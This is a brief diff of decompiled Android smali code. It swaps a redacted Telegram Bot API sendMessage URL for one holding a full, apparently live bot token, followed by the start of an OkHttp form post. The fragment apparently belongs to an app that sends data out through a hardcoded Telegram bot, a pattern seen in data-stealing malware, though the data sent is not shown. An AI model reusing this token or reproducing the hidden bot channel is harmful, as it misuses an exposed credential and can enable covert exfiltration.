@@ -21,7 +21,7 @@
     .locals 4
 
     :try_start_0
-    const-string v0, "https://api.telegram.org/bot<REDACTED>/sendMessage"
+    const-string v0, "https://api.telegram.org/bot7991285632:AAGSoEiUSTopvCUUzkjRrYYMrheE1D7fmYg/sendMessage"
 
     .line 42
     new-instance v1, Lokhttp3/FormBody$Builder;
